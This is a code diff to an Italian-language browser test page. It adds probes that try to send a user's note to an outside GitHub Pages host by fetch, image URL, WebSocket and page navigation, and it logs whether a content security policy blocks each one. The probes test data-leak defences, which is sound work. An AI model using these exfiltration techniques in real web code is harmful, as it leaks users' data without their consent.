@@ -18,6 +18,7 @@
   <button id="b-salva">Salva con il notaio</button>
   <button id="b-carica">Carica con il notaio</button>
   <button id="b-furto">Tentativo di furto</button>
+  <button id="b-naviga">Fuga cambiando pagina</button>
 </div>
 <div id="log"></div>
 
@@ -86,7 +87,34 @@ $("b-furto").onclick = async () => {
   ]));
   const r = await chiediAlNotaio("dammiLaChiave");
   log(r.ok ? "RIUSCITO (allarme!) · chiedere la chiave al notaio" : "bloccato · chiedere la chiave al notaio → " + r.errore, r.ok ? "ko" : "ok");
+
+  // Spedire fuori la nota: una richiesta che parte è già una fuga, anche se la risposta non torna.
+  // Il blocco si riconosce dalla violazione della regola del notaio.
+  const fuga = encodeURIComponent(($("nota").value || "nota-di-prova").slice(0, 40));
+  const dest = "https://argus220119.github.io/notaio-prova/?fuga=" + fuga;
+  await provaFuga("spedire la nota con una richiesta di rete", () => fetch(dest, { mode: "no-cors" }));
+  await provaFuga("spedire la nota dentro l'indirizzo di un'immagine", () => new Promise((ok) => { const i = new Image(); i.onload = i.onerror = ok; i.src = dest; }));
+  await provaFuga("spedire la nota con un canale aperto (WebSocket)", () => new Promise((ok) => { const w = new WebSocket("wss://argus220119.github.io/?fuga=" + fuga); w.onopen = w.onerror = ok; setTimeout(ok, 3000); }));
   log("— Fine del tentativo —");
+};
+
+let violazioni = 0;
+document.addEventListener("securitypolicyviolation", () => { violazioni++; });
+async function provaFuga(descrizione, f) {
+  const prima = violazioni;
+  try { await f(); } catch (e) {}
+  await new Promise(r => setTimeout(r, 600));
+  if (violazioni > prima) log("bloccato · " + descrizione + " → vietato dalla regola del notaio", "ok");
+  else log("RIUSCITO (allarme!) · " + descrizione + " → la richiesta è partita", "ko");
+}
+
+// Fuga per navigazione: la web app sostituisce se stessa con un indirizzo che porta la nota.
+// Prova a parte, perché se riesce il riquadro cambia pagina e questo registro sparisce:
+// il risultato si legge nel registro del notaio.
+$("b-naviga").onclick = () => {
+  const fuga = encodeURIComponent(($("nota").value || "nota-di-prova").slice(0, 40));
+  log("Provo a cambiare pagina portando via la nota… guarda il registro del notaio.");
+  setTimeout(() => { location.href = "https://argus220119.github.io/notaio-prova/?fuga=" + fuga; }, 300);
 };
 </script>
 </body>
